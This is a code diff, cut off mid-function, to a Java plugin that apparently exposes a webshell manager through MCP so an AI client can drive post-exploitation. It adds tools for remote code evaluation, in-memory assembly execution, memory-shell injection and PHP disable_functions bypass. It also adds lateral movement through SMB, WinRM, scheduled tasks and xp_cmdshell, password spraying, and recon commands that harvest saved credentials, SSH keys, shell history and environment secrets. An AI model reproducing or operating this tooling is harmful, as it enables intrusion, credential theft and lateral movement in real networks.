@@ -221,6 +221,7 @@ public class McpService implements Plugin {
             server.createContext("/message", new MessageHandler());
             server.createContext("/health", new HealthHandler());
             server.createContext("/config", new ConfigHandler());
+            server.createContext("/mcp", new StreamableHandler());
             server.start();
             running = true;
             refreshUiState();
@@ -230,6 +231,7 @@ public class McpService implements Plugin {
             log("[MCP] \u8bbf\u95ee\u5730\u5740:");
             for (String u : listAccessUrls()) log("  " + u);
             log("[MCP] \u63a8\u8350 SSE: http://" + primary + ":" + port + "/sse");
+            log("[MCP] Streamable HTTP: http://" + primary + ":" + port + "/mcp");
             log("[MCP] \u5ba2\u6237\u7aef\u9700\u8981 Header: Authorization: Bearer <token>");
             if (!isLoopbackBind(bindHost)) {
                 log("[MCP] \u8b66\u544a: \u5df2\u7ed1\u5b9a\u975e\u672c\u673a\u5730\u5740\uff0c\u8bf7\u786e\u4fdd\u9632\u706b\u5899\u4e0e Token \u4e0d\u6cc4\u9732");
@@ -725,6 +727,7 @@ public class McpService implements Plugin {
             server.createContext("/message", dummy.new MessageHandler());
             server.createContext("/health", dummy.new HealthHandler());
             server.createContext("/config", dummy.new ConfigHandler());
+            server.createContext("/mcp", dummy.new StreamableHandler());
             server.start();
             running = true;
             String primary = preferredAccessHost();
@@ -738,6 +741,7 @@ public class McpService implements Plugin {
             System.out.println();
             for (String u : listAccessUrls()) {
                 System.out.println("  " + u + "/sse");
+                System.out.println("  " + u + "/mcp  (Streamable HTTP)");
             }
             System.out.println();
             System.out.println("Authorization: Bearer " + authToken);
@@ -1181,11 +1185,19 @@ public class McpService implements Plugin {
     private String dispatch(String method, Object params, Object id) {
         try {
             switch (method) {
-                case "initialize":
+                case "initialize": {
+                    // echo the client's protocolVersion when present (newer streamable clients
+                    // abort if the server answers with an older fixed version)
+                    String pv = "2024-11-05";
+                    if (params instanceof Map) {
+                        Object cpv = ((Map<String, Object>) params).get("protocolVersion");
+                        if (cpv != null && !String.valueOf(cpv).isEmpty()) pv = String.valueOf(cpv);
+                    }
                     return j("jsonrpc","2.0","id",id,"result",
                         m("capabilities", m("tools", m()),
                           "serverInfo", m("name","gsl5-mcp","version","2.0.0"),
-                          "protocolVersion","2024-11-05"));
+                          "protocolVersion", pv));
+                }
                 case "tools/list": return toolsList(id);
                 case "tools/call": return toolsCall(params, id);
                 case "notifications/initialized": return j("jsonrpc","2.0","id",id,"result",m());
@@ -1445,6 +1457,24 @@ public class McpService implements Plugin {
         sb.append(",").append(t("settings_set","\u4fee\u6539\u5e94\u7528\u8bbe\u7f6e", p("key",s("\u5fc5\u586b"),"value",s("\u5fc5\u586b"))));
                 sb.append(",").append(t("config_read","\u8bfb\u53d6 config.yaml", p()));
         sb.append(",").append(t("config_write","\u5199\u5165 config.yaml", p("content",s("\u5185\u5bb9"))));
+        // ==== plugin driver / presets + async tasks (2026-11-26) ====
+        sb.append(",").append(t("plugin_invoke","通用插件驱动: 反射实例化任意插件, 设置输入字段, 点击按钮, 收集结果文本 (覆盖未做MCP封装的所有插件)", p("shellId",s("必填"),"plugin",s("必填, 插件注解名或类简名, 如 MemoryShellInject/PortScan/BypassDisableFunctions"),"fields",s("可选, {字段名:值} 写入 JTextField/JTextArea/JComboBox/JCheckBox"),"action",s("可选, 按钮方法名如 injectButtonClick; 缺省自动取第一个 *ButtonClick"),"waitMs",s("可选, 等结果稳定超时毫秒, 默认30000"))));
+        sb.append(",").append(t("plugin_evalcode","目标端执行代码: Java(客户端编译后下发)/PHP(原生eval), 走 EvalCode 插件通道", p("shellId",s("必填"),"code",s("必填, 代码内容"))));
+        sb.append(",").append(t("plugin_execassembly","C#/NetCore 内存加载执行本地 .NET 程序集 (InlineExecuteAssembly, 不落地)", p("shellId",s("必填"),"localPath",s("必填, 操作机上程序集路径"),"args",s("可选, 命令行参数"))));
+        sb.append(",").append(t("plugin_portscan","目标侧端口扫描 (走 PortScan 插件; 大范围建议用 mcp_task_start 异步)", p("shellId",s("必填"),"host",s("必填"),"ports",s("必填, 如 80,443,3306-3389"),"onlyOpen",s("可选, 默认true"))));
+        sb.append(",").append(t("plugin_enumdbconn","枚举目标端应用已配置的数据库连接 (ShellDriver, Java载荷)", p("shellId",s("必填"))));
+        sb.append(",").append(t("plugin_memshell_inject","向目标容器注入 Godzilla 内存马 (会污染容器影响后续测试, 谨慎使用)", p("shellId",s("必填"),"pass",s("必填"),"key",s("必填"))));
+        sb.append(",").append(t("plugin_bypass_df","PHP disable_functions 绕过 (mem=LD_PRELOAD/env=putenv/fpm=FastCGI/amc=mod_cgi)", p("shellId",s("必填"),"mode",s("必填, mem|env|fpm|amc"),"command",s("必填, 要执行的命令"),"tempPath",s("可选, 临时目录"))));
+        // ==== intranet pivot toolkit (via shell command execution, 2026-11-26) ====
+        sb.append(",").append(t("net_recon","内网情报采集(经当前shell执行): ipconfig/route/arp/域信息/本机管理员/共享/已存凭据(cmdkey)/RDP最近连接/防火墙/杀软, 输出结构化 YAML + candidate_ips 与下一步建议", p("shellId",s("必填"))));
+        sb.append(",").append(t("net_scan","从shell所在主机发起内网扫描(流量不出网): TCP端口/存活, 输出 alive + 按主机分组的 open 端口 + 服务名; 大网段请用 mcp_task_start", p("shellId",s("必填"),"hosts",s("必填, ip列表或 CIDR, 如 10.0.0.0/24 或 10.0.0.1,10.0.0.2"),"ports",s("可选, 默认 22,80,135,139,443,445,1433,3306,3389,5432,6379,8080,9200"),"mode",s("可选, tcp|alive, 默认 tcp"))));
+        sb.append(",").append(t("pivot_exec","从当前shell横向到内网其他主机执行命令: smb(WMI Win32_Process.Create)|winrm(NTLM)|atexec(计划任务)|mssql(xp_cmdshell)|redis|ssh, 统一入参/输出", p("shellId",s("必填"),"proto",s("必填, smb|winrm|atexec|mssql|redis|ssh"),"host",s("必填, 目标内网IP"),"cmd",s("必填, 要执行的命令"),"user",s("可选, 默认 administrator/root"),"pass",s("可选"),"domain",s("可选, Windows 域名"),"port",s("可选, 按协议默认"))));
+        sb.append(",").append(t("cred_spray","口令喷洒(经shell, SMB IPC$ 认证探测, 锁定感知): 多主机×多用户×多口令, 返回有效凭据对", p("shellId",s("必填"),"hosts",s("必填, 逗号分隔"),"users",s("必填, 逗号分隔"),"passwords",s("必填, 逗号分隔"),"domain",s("可选"),"delayMs",s("可选, 每次尝试间隔, 默认300"))));
+        sb.append(",").append(t("pivot_tool","把操作机上的工具(exe/脚本/fscan)经当前shell投递到目标主机, 返回运行命令模板", p("shellId",s("必填"),"localPath",s("必填, 本地文件"),"remoteDir",s("可选, 默认 C:\\Windows\\Temp 或 /tmp"),"run",s("可选, 自定义运行模板, {file}=远端路径"))));
+        sb.append(",").append(t("mcp_task_start","异步任务: 后台运行任意工具立即返回 taskId (适合扫描/长耗时)", p("tool",s("必填, 工具名如 plugin_portscan"),"args",s("可选, 该工具的参数对象"))));
+        sb.append(",").append(t("mcp_task_poll","查询异步任务状态与结果", p("taskId",s("必填"))));
+        sb.append(",").append(t("mcp_task_list","列出全部异步任务", p()));
+        sb.append(",").append(t("mcp_task_cancel","取消异步任务 (中断执行线程)", p("taskId",s("必填"))));
         sb.append(",").append(t("mcp_config","\u751f\u6210/\u5199\u5165 Claude \u6216 Codex \u7684 MCP \u914d\u7f6e", p("client",s("\u53ef\u9009:claude|codex|all,\u9ed8\u8ba4claude"),"outputPath",s("\u53ef\u9009,\u5199\u51fa\u6587\u4ef6\u8def\u5f84"),"host",s("\u53ef\u9009,\u7f51\u5361IP/\u57df\u540d,auto=\u81ea\u52a8"),"write",s("\u53ef\u9009:true=\u5199\u5165\u672c\u673a\u9ed8\u8ba4\u8def\u5f84"))));
         sb.append(",").append(t("mcp_status","MCP \u670d\u52a1\u72b6\u6001(\u542b\u7ed1\u5b9a\u5730\u5740/\u53ef\u8bbf\u95eeURL)", p()));
         sb.append(",").append(t("oplog_query","\u67e5\u8be2\u56e2\u961f\u64cd\u4f5c\u65e5\u5fd7", p("limit",i(),"action",s("\u53ef\u9009"))));
@@ -1477,7 +1507,17 @@ public class McpService implements Plugin {
         Map<String, Object> a = (Map<String, Object>) p.getOrDefault("arguments", new java.util.HashMap<>());
         String text;
         try {
-            switch (name) {
+            text = executeToolByName(name, a);
+        } catch (Exception e) {
+            text = "执行失败: " + e.getClass().getSimpleName() + ": " + (e.getMessage() != null ? e.getMessage() : "");
+        }
+        return j("jsonrpc","2.0","id",id,"result",m("content",a(m("type","text","text",text))));
+    }
+
+    /** Single dispatch point for every tool by name; also the entry used by async tasks. */
+    private String executeToolByName(String name, Map<String, Object> a) throws Exception {
+        String text;
+        switch (name) {
                 case "shell_count":  text = shellCount(a); break;
                 case "shell_search": text = shellSearch(a); break;
                 case "shell_list":   text = shellList(a); break;
@@ -1528,15 +1568,30 @@ public class McpService implements Plugin {
                 case "shell_backup": text = shellBackup(a); break;
                 case "mcp_status":  text = mcpStatus(a); break;
                 case "mcp_config":  text = mcpConfig(a); break;
+                // ==== generic plugin driver + curated plugin presets (2026-11-26) ====
+                case "plugin_invoke": text = pluginInvoke(a); break;
+                case "plugin_evalcode": text = pluginEvalCode(a); break;
+                case "plugin_execassembly": text = pluginExecAssembly(a); break;
+                case "plugin_portscan": text = pluginPortScan(a); break;
+                case "plugin_enumdbconn": text = pluginEnumDbConn(a); break;
+                case "plugin_memshell_inject": text = pluginMemShellInject(a); break;
+                case "plugin_bypass_df": text = pluginBypassDf(a); break;
+                // ==== intranet pivot toolkit (via shell command execution, 2026-11-26) ====
+                case "net_recon":    text = netRecon(a); break;
+                case "net_scan":     text = netScan(a); break;
+                case "pivot_exec":   text = pivotExec(a); break;
+                case "cred_spray":   text = credSpray(a); break;
+                case "pivot_tool":   text = pivotTool(a); break;
+                // ==== async task machinery ====
+                case "mcp_task_start": text = taskStart(a); break;
+                case "mcp_task_poll":  text = taskPoll(a); break;
+                case "mcp_task_list":  text = taskList(a); break;
+                case "mcp_task_cancel": text = taskCancel(a); break;
                 default: {
-                    text = callPluginTool(name, a);
-                    break;
+                    return callPluginTool(name, a);
                 }
             }
-        } catch (Exception e) {
-            text = "\u6267\u884c\u5931\u8d25: " + e.getClass().getSimpleName() + ": " + (e.getMessage() != null ? e.getMessage() : "");
-        }
-        return j("jsonrpc","2.0","id",id,"result",m("content",a(m("type","text","text",text))));
+        return text;
     }
 
     // ==================== IMPLEMENTATIONS ====================
@@ -3636,6 +3691,851 @@ public class McpService implements Plugin {
         }
         return sb.toString();
     }
+    // ==================== GENERIC PLUGIN DRIVER (plugin_invoke, 2026-11-26) ====================
+    // Reflectively instantiates any scanned plugin, fills its input components,
+    // clicks a button handler and collects text/table output. This covers every
+    // plugin that has no hand-written @McpTool without touching jar-only classes.
+
+    private static String str(Object o) {
+        if (o == null) return null;
+        String s = String.valueOf(o);
+        return s.isEmpty() || "null".equals(s) ? null : s;
+    }
+
+    private Class<?> findPluginClass(String pluginName, String payloadName) {
+        java.util.List<Class> classes = scanPluginClasses();
+        Class<?> fallback = null;
+        for (Class<?> c : classes) {
+            PluginAnnotation pa = c.getAnnotation(PluginAnnotation.class);
+            if (pa == null) continue;
+            boolean nameHit = pa.Name().equalsIgnoreCase(pluginName)
+                    || c.getSimpleName().equalsIgnoreCase(pluginName);
+            if (!nameHit) continue;
+            if (payloadName != null && payloadName.equals(pa.payloadName())) return c;
+            if (fallback == null) fallback = c;
+        }
+        return fallback;
+    }
+
+    private static java.lang.reflect.Field findFieldOf(Class<?> c, String name) {
+        while (c != null && c != Object.class) {
+            try { return c.getDeclaredField(name); } catch (NoSuchFieldException e) { c = c.getSuperclass(); }
+        }
+        return null;
+    }
+
+    private boolean setFieldValue(Object owner, String name, Object value) throws Exception {
+        java.lang.reflect.Field f = findFieldOf(owner.getClass(), name);
+        if (f == null) return false;
+        f.setAccessible(true);
+        Object target = f.get(owner);
+        String v = String.valueOf(value);
+        if (target instanceof javax.swing.JTextField) { ((javax.swing.JTextField) target).setText(v); return true; }
+        if (target instanceof javax.swing.text.JTextComponent) { ((javax.swing.text.JTextComponent) target).setText(v); return true; }
+        if (target instanceof javax.swing.JComboBox) {
+            javax.swing.JComboBox<?> cb = (javax.swing.JComboBox<?>) target;
+            for (int i = 0; i < cb.getItemCount(); i++) {
+                Object it = cb.getItemAt(i);
+                if (it != null && v.equalsIgnoreCase(String.valueOf(it))) { cb.setSelectedIndex(i); return true; }
+            }
+            return false;
+        }
+        if (target instanceof javax.swing.JToggleButton) { ((javax.swing.JToggleButton) target).setSelected(Boolean.parseBoolean(v)); return true; }
+        Class<?> ft = f.getType();
+        if (ft == String.class) { f.set(owner, v); return true; }
+        if (ft == boolean.class || ft == Boolean.class) { f.set(owner, Boolean.valueOf(Boolean.parseBoolean(v))); return true; }
+        if (ft == int.class || ft == Integer.class) {
+            try { f.set(owner, Integer.valueOf(v.trim())); return true; } catch (NumberFormatException e) { return false; }
+        }
+        return false;
+    }
+
+    private String dumpTable(javax.swing.JTable t, String name) {
+        StringBuilder sb = new StringBuilder("[").append(name).append("]\n");
+        javax.swing.table.TableModel m = t.getModel();
+        int rows = m.getRowCount(), cols = m.getColumnCount();
+        if (rows == 0) return "";
+        for (int j = 0; j < cols; j++) { if (j > 0) sb.append('\t'); sb.append(m.getColumnName(j)); }
+        sb.append('\n');
+        for (int i = 0; i < rows; i++) {
+            for (int j = 0; j < cols; j++) { if (j > 0) sb.append('\t'); Object cv = m.getValueAt(i, j); sb.append(cv == null ? "" : String.valueOf(cv)); }
+            sb.append('\n');
+        }
+        return sb.toString();
+    }
+
+    private String collectPluginOutput(Object plugin) {
+        StringBuilder areas = new StringBuilder();
+        StringBuilder tables = new StringBuilder();
+        Class<?> c = plugin.getClass();
+        while (c != null && c != Object.class) {
+            for (java.lang.reflect.Field f : c.getDeclaredFields()) {
+                f.setAccessible(true);
+                Object v;
+                try { v = f.get(plugin); } catch (Throwable t) { continue; }
+                if (v instanceof javax.swing.text.JTextComponent) {
+                    String txt = ((javax.swing.text.JTextComponent) v).getText();
+                    if (txt != null && txt.trim().length() > 0) {
+                        if (f.getName().toLowerCase().contains("result")) areas.insert(0, txt + "\n");
+                        else areas.append("[").append(f.getName()).append("]\n").append(txt).append("\n");
+                    }
+                } else if (v instanceof javax.swing.JTable) {
+                    tables.append(dumpTable((javax.swing.JTable) v, f.getName()));
+                }
+            }
+            c = c.getSuperclass();
+        }
+        if (areas.length() > 0) return areas.toString().trim();
+        return tables.toString().trim();
+    }
+
+    private java.lang.reflect.Method findClickMethod(Class<?> clazz, String name) {
+        Class<?> c = clazz;
+        while (c != null && c != Object.class) {
+            for (java.lang.reflect.Method m : c.getDeclaredMethods()) {
+                if (m.getName().equals(name) && m.getParameterTypes().length == 1) return m;
+            }
+            c = c.getSuperclass();
+        }
+        return null;
+    }
+
+    /** Core driver: init plugin on shell, fill fields, click handler, wait for stable output. */
+    private String drivePlugin(ShellEntity sh, String pluginName, Map<String, Object> fields,
+                               String action, long waitMs) throws Exception {
+        Class<?> clazz = findPluginClass(pluginName, sh.getPayload());
+        if (clazz == null) throw new RuntimeException("未找到插件: " + pluginName + " (payload=" + sh.getPayload() + ")");
+        Object plugin = clazz.newInstance();
+        java.lang.reflect.Method init = null;
+        for (java.lang.reflect.Method m : clazz.getMethods()) {
+            if ("init".equals(m.getName()) && m.getParameterTypes().length == 1
+                    && m.getParameterTypes()[0] == ShellEntity.class) { init = m; break; }
+        }
+        if (init == null) throw new RuntimeException("插件无 init(ShellEntity): " + clazz.getName());
+        init.invoke(plugin, sh);
+        for (Map.Entry<String, Object> e : fields.entrySet()) {
+            if (!setFieldValue(plugin, e.getKey(), e.getValue())) {
+                throw new RuntimeException("字段设置失败(名字/类型不符): " + e.getKey());
+            }
+        }
+        java.lang.reflect.Method handler;
+        if (action != null && !action.isEmpty()) {
+            handler = findClickMethod(clazz, action);
+            if (handler == null) throw new RuntimeException("未找到方法: " + action);
+        } else {
+            handler = null;
+            Class<?> c = clazz;
+            outer:
+            while (c != null && c != Object.class) {
+                for (java.lang.reflect.Method m : c.getDeclaredMethods()) {
+                    if (m.getName().endsWith("ButtonClick") && m.getParameterTypes().length == 1) { handler = m; break outer; }
+                }
+                c = c.getSuperclass();
+            }
+            if (handler == null) throw new RuntimeException("插件无 *ButtonClick 方法, 请显式传 action");
+        }
+        handler.setAccessible(true);
+        try {
+            handler.invoke(plugin, new Object[]{ null });
+        } catch (java.lang.reflect.InvocationTargetException ite) {
+            Throwable c = ite.getCause() != null ? ite.getCause() : ite;
+            throw new RuntimeException("插件执行异常: " + c.getClass().getName() + ": " + c.getMessage());
+        }
+        String last = collectPluginOutput(plugin);
+        int stable = 0;
+        long deadline = System.currentTimeMillis() + waitMs;
+        while (System.currentTimeMillis() < deadline && stable < 3) {
+            Thread.sleep(400);
+            String now = collectPluginOutput(plugin);
+            if (now.equals(last)) stable++;
+            else { stable = 0; last = now; }
+        }
+        return last.length() == 0 ? "(插件未产生文本输出; 结果可能在表格/弹窗, 或执行失败被插件内吞)" : last;
+    }
+
+    @SuppressWarnings("unchecked")
+    private String pluginInvoke(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        String pluginName = str(a.get("plugin"));
+        if (pluginName == null) throw new RuntimeException("缺少参数: plugin");
+        Map<String, Object> fields = a.get("fields") instanceof Map
+                ? (Map<String, Object>) a.get("fields") : new java.util.HashMap<String, Object>();
+        String action = str(a.get("action"));
+        long waitMs = str(a.get("waitMs")) == null ? 30000L : Long.parseLong(str(a.get("waitMs")));
+        return drivePlugin(sh, pluginName, fields, action, waitMs);
+    }
+
+    // ---- curated presets: clean schemas over the same driver ----
+
+    private String pluginEvalCode(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        String code = str(a.get("code"));
+        if (code == null) throw new RuntimeException("缺少参数: code");
+        Map<String, Object> fields = new java.util.HashMap<String, Object>();
+        String pluginName, action;
+        if ("PhpDynamicPayload".equals(sh.getPayload())) {
+            pluginName = "P_Eval_Code"; fields.put("phpCodeTextArea", code); action = "runCodeButtonClick";
+        } else if ("JavaDynamicPayload".equals(sh.getPayload())) {
+            pluginName = "EvalCode"; fields.put("javaCodeTextArea", code); action = "runJavaCodeButtonClick";
+        } else {
+            throw new RuntimeException("EvalCode 暂不支持 payload: " + sh.getPayload());
+        }
+        return drivePlugin(sh, pluginName, fields, action, 60000L);
+    }
+
+    private String pluginExecAssembly(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        String localPath = str(a.get("localPath"));
+        if (localPath == null) throw new RuntimeException("缺少参数: localPath");
+        if (!new java.io.File(localPath).isFile()) throw new RuntimeException("本地文件不存在: " + localPath);
+        Map<String, Object> fields = new java.util.HashMap<String, Object>();
+        fields.put("executableAssemblyFileTextField", localPath);
+        String args = str(a.get("args"));
+        if (args != null) fields.put("commandLineTextField", args);
+        return drivePlugin(sh, "InlineExecuteAssembly", fields, "runButtonClick", 120000L);
+    }
+
+    private String pluginPortScan(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        String host = str(a.get("host"));
+        String ports = str(a.get("ports"));
+        if (host == null || ports == null) throw new RuntimeException("缺少参数: host/ports");
+        Map<String, Object> fields = new java.util.HashMap<String, Object>();
+        fields.put("hostTextField", host);
+        fields.put("portTextField", ports);
+        String onlyOpen = str(a.get("onlyOpen"));
+        fields.put("onlyOpenPortCheckBox", onlyOpen == null ? "true" : onlyOpen);
+        long waitMs = str(a.get("waitMs")) == null ? 180000L : Long.parseLong(str(a.get("waitMs")));
+        return drivePlugin(sh, "PortScan", fields, "scanButtonClick", waitMs);
+    }
+
+    private String pluginEnumDbConn(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        return drivePlugin(sh, "EnumDatabaseConn", new java.util.HashMap<String, Object>(),
+                "enumDatabaseConnButtonClick", 60000L);
+    }
+
+    private String pluginMemShellInject(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        String pass = str(a.get("pass"));
+        String key = str(a.get("key"));
+        if (pass == null || key == null) throw new RuntimeException("缺少参数: pass/key");
+        Map<String, Object> fields = new java.util.HashMap<String, Object>();
+        fields.put("passwordTextField", pass);
+        fields.put("keyTextField", key);
+        String r = drivePlugin(sh, "MemoryShellInject", fields, "injectButtonClick", 60000L);
+        return "[警告] 内存马注入会污染容器, 同容器后续测试可能受影响\n" + r;
+    }
+
+    private String pluginBypassDf(Map<String, Object> a) throws Exception {
+        ShellEntity sh = getShellInit(a);
+        String mode = str(a.get("mode"));
+        String command = str(a.get("command"));
+        if (mode == null || command == null) throw new RuntimeException("缺少参数: mode/command");
+        String cmdField, tmpField, action;
+        if ("mem".equals(mode)) { cmdField = "memCommandTextField"; tmpField = "memTempPathTextField"; action = "memRunButtonClick"; }
+        else if ("env".equals(mode)) { cmdField = "envCommandTextField"; tmpField = "envTempPathTextField"; action = "envRunButtonClick"; }
+        else if ("fpm".equals(mode)) { cmdField = "fpmCommandTextField"; tmpField = "fpmTempPathTextField"; action = "fpmRunButtonClick"; }
+        else if ("amc".equals(mode)) { cmdField = "amcCommandTextField"; tmpField = null; action = "amcRunButtonClick"; }
+        else throw new RuntimeException("mode 必须是 mem|env|fpm|amc");
+        Map<String, Object> fields = new java.util.HashMap<String, Object>();
+        fields.put(cmdField, command);
+        String tempPath = str(a.get("tempPath"));
+        if (tmpField != null && tempPath != null) fields.put(tmpField, tempPath);
+        return drivePlugin(sh, "BypassDisableFunctions", fields, action, 90000L);
+    }
+
+    // ==================== INTRANET PIVOT TOOLKIT via shell command execution (2026-11-26) ====================
+    // Design: MCP is the brain, the shell is the leg. Every tool below only uses
+    // pl.execCommand() on the current shell, parses the raw output into structured
+    // JSON, and returns it so the AI can pick the next hop without reading walls of text.
+
+    private static boolean isWindowsShell(Payload pl) {
+        String os = pl.getOsInfo();
+        return os != null && os.toLowerCase().contains("win");
+    }
+
+    private static String execRaw(Payload pl, String cmd, boolean isWin) {
+        if (isWin && cmd.contains("\n")) cmd = "cmd /c " + cmd.replace("\r", "").replace("\n", " & ");
+        String r = pl.execCommand(cmd);
+        return r == null ? "" : r;
+    }
+
+    /** Run a command, return trimmed output or "(timeout/empty)" marker; never throws. */
+    private static String safeExec(Payload pl, String cmd, boolean isWin) {
+        try {
+            String r = execRaw(pl, cmd, isWin).trim();
+            return r.isEmpty() ? "(no output)" : r;
+        } catch (Throwable t) {
+            return "(error: " + t.getClass().getSimpleName() + ": " + t.getMessage() + ")";
+        }
+    }
+
+    private static java.util.Set<String> ipv4Set(String text) {
+        java.util.Set<String> out = new java.util.LinkedHashSet<String>();
+        java.util.regex.Matcher m = java.util.regex.Pattern
+                .compile("\\b((?:\\d{1,3}\\.){3}\\d{1,3})\\b").matcher(text);
+        while (m.find()) out.add(m.group(1));
+        return out;
+    }
+
+    /** net_recon: one-shot structured intel dump from the shell's vantage point. */
+    private String netRecon(Map<String, Object> a) {
+        if (str(a.get("shellId")) == null) throw new RuntimeException("缺少参数: shellId");
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        boolean win = isWindowsShell(pl);
+        java.util.LinkedHashMap<String, Object> r = new java.util.LinkedHashMap<String, Object>();
+        r.put("vantage", sh.getUrl() == null ? "" : sh.getUrl());
+        r.put("os", pl.getOsInfo());
+        r.put("whoami", safeExec(pl, win ? "whoami" : "id", win));
+        r.put("hostname", safeExec(pl, "hostname", win));
+        if (win) {
+            r.put("ipconfig", safeExec(pl, "ipconfig /all", win));
+            r.put("route", safeExec(pl, "route print -4", win));
+            r.put("arp", safeExec(pl, "arp -a", win));
+            r.put("netstat_listening", safeExec(pl, "netstat -ano | findstr LISTENING", win));
+            r.put("domain", safeExec(pl, "wmic ntdomain get DnsForestName,DomainControllerName,DomainName 2>nul", win));
+            r.put("domain_controllers", safeExec(pl, "nltest /dclist: 2>nul", win));
+            r.put("domain_admins", safeExec(pl, "net group \"Domain Admins\" /domain 2>nul", win));
+            r.put("local_admins", safeExec(pl, "net localgroup administrators", win));
+            r.put("local_users", safeExec(pl, "net user", win));
+            r.put("domain_computers_sample", safeExec(pl, "net group \"Domain Computers\" /domain 2>nul", win));
+            r.put("shares", safeExec(pl, "net share", win));
+            r.put("saved_cred", safeExec(pl, "cmdkey /list", win));
+            r.put("saved_dpapi_blobs", safeExec(pl, "dir /b /a %APPDATA%\\Microsoft\\Credentials 2>nul", win));
+            r.put("proxy", safeExec(pl, "netsh winhttp show proxy", win));
+            r.put("rdp_status", safeExec(pl, "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections", win));
+            r.put("winrm_status", safeExec(pl, "winrm enumerate winrm/config/listener 2>nul", win));
+            r.put("firewall_profiles", safeExec(pl, "netsh advfirewall show allprofiles state", win));
+            r.put("recent_rdp", safeExec(pl, "reg query \"HKCU\\Software\\Microsoft\\Terminal Server Client\\Servers\" 2>nul", win));
+            r.put("mounted_shares", safeExec(pl, "net use", win));
+            r.put("scheduled_tasks", safeExec(pl, "schtasks /query /fo LIST 2>nul | findstr /i \"TaskName\"", win));
+            r.put("antivirus", safeExec(pl, "wmic /namespace:\\\\root\\SecurityCenter2 path AntiVirusProduct get displayName 2>nul", win));
+            r.put("lateral_tools", safeExec(pl, "where powershell psexec wmic net session winrm 2>nul", win));
+            r.put("password_hints", safeExec(pl,
+                    "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\UnattendedInstall\" 2>nul & reg query HKCU\\Software\\SimonTatham\\PuTTY\\Sessions 2>nul", win));
+        } else {
+            r.put("ip_addr", safeExec(pl, "ip addr 2>/dev/null || ifconfig -a", win));
+            r.put("route", safeExec(pl, "ip route 2>/dev/null || route -n", win));
+            r.put("arp", safeExec(pl, "ip neigh 2>/dev/null || arp -a", win));
+            r.put("netstat_listening", safeExec(pl, "netstat -tlnp 2>/dev/null || ss -tlnp", win));
+            r.put("resolv", safeExec(pl, "cat /etc/resolv.conf /etc/hosts 2>/dev/null", win));
+            r.put("ssh_dir", safeExec(pl, "ls -la ~/.ssh /root/.ssh 2>/dev/null; cat ~/.ssh/config 2>/dev/null", win));
+            r.put("known_hosts_sample", safeExec(pl, "cut -d' ' -f1 ~/.ssh/known_hosts 2>/dev/null | head -50", win));
+            r.put("history_hints", safeExec(pl, "grep -hiE 'ssh |sshpass|mysql |-p|passw|redis|token' ~/.bash_history ~/.mysql_history 2>/dev/null | tail -40", win));
+            r.put("env_secrets", safeExec(pl, "env | grep -iE 'pass|secret|token|key' 2>/dev/null", win));
+            r.put("proc_hints", safeExec(pl, "ps aux 2>/dev/null | grep -iE 'java|mysql|redis|nginx|tomcat|docker|kube' | grep -v grep | head -20", win));
+            r.put("docker_socket", safeExec(pl, "ls -la /var/run/docker.sock 2>/dev/null; docker ps 2>/dev/null", win));
+            r.put("cron", safeExec(pl, "ls -la /etc/cron* 2>/dev/null; crontab -l 2>/dev/null", win));
+            r.put("sudo", safeExec(pl, "sudo -n -l 2>&1 | head -20", win));
+            r.put("kernel", safeExec(pl, "uname -a; cat /etc/os-release 2>/dev/null | head -3", win));
+        }
+        // Derive candidate segments / live neighbours from the raw dumps
+        java.util.Set<String> segments = new java.util.LinkedHashSet<String>();
+        java.util.Set<String> neighbours = new java.util.LinkedHashSet<String>();
+        for (String k : new String[]{"ipconfig", "ip_addr"}) {
+            Object v = r.get(k);
+            if (v instanceof String) segments.addAll(ipv4Set((String) v));
+        }
+        for (String k : new String[]{"arp", "recent_rdp", "mounted_shares", "known_hosts_sample"}) {
+            Object v = r.get(k);
+            if (v instanceof String) neighbours.addAll(ipv4Set((String) v));
+        }
+        r.put("candidate_ips", new java.util.ArrayList<String>(neighbours));
+        r.put("seen_ips", new java.util.ArrayList<String>(segments));
+        r.put("_next", "net_scan hosts=<candidate_ips 或网段> → cred_spray → pivot_exec");
+        return yaml.dump(r);
+    }
+
+    /** net_scan: port/alive scan executed FROM the shell host, structured result. */
+    private String netScan(Map<String, Object> a) {
+        if (str(a.get("shellId")) == null) throw new RuntimeException("缺少参数: shellId");
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        boolean win = isWindowsShell(pl);
+        String hosts = str(a.get("hosts"));
+        String ports = str(a.get("ports"));
+        String mode = str(a.get("mode"));
+        if (hosts == null) throw new RuntimeException("缺少参数: hosts (ip 列表或 CIDR, 如 10.0.0.0/24 或 10.0.0.1,10.0.0.2)");
+        if (ports == null) ports = "22,80,135,139,443,445,1433,3306,3389,5432,6379,8080,9200";
+        if (mode == null) mode = "tcp";
+        boolean aliveOnly = "alive".equals(mode) || "ping".equals(mode);
+        String cmd;
+        String raw;
+        if (win) {
+            // PowerShell runspace parallel Test-NetConnection; CIDR expanded inline
+            String ps = aliveOnly
+                ? "$ProgressPreference='SilentlyContinue'; $r=@(); foreach($h in @(" + csv(hosts) + ")){ if(Test-Connection -ComputerName $h -Count 1 -Quiet -ErrorAction SilentlyContinue){$r+=$h} }; $r -join \"`n\""
+                : "$ProgressPreference='SilentlyContinue'; $out=@(); $hs=@(" + csv(hosts) + "); $ps=@(" + ports + "); foreach($h in $hs){ foreach($p in $ps){ $c=New-Object Net.Sockets.TcpClient; $ar=$c.BeginConnect($h,$p,$null,$null); if($ar.AsyncWaitHandle.WaitOne(600) -and $c.Connected){$out+=(\"{0}:{1}\" -f $h,$p)}; $c.Close() } }; $out -join \"`n\"";
+            cmd = "powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"" + ps.replace("\"", "\\\"") + "\"";
+            raw = safeExec(pl, cmd, win);
+        } else {
+            if (aliveOnly) {
+                cmd = "for h in " + hosts.replace(",", " ") + "; do ping -c1 -W1 $h >/dev/null 2>&1 && echo $h; done";
+            } else {
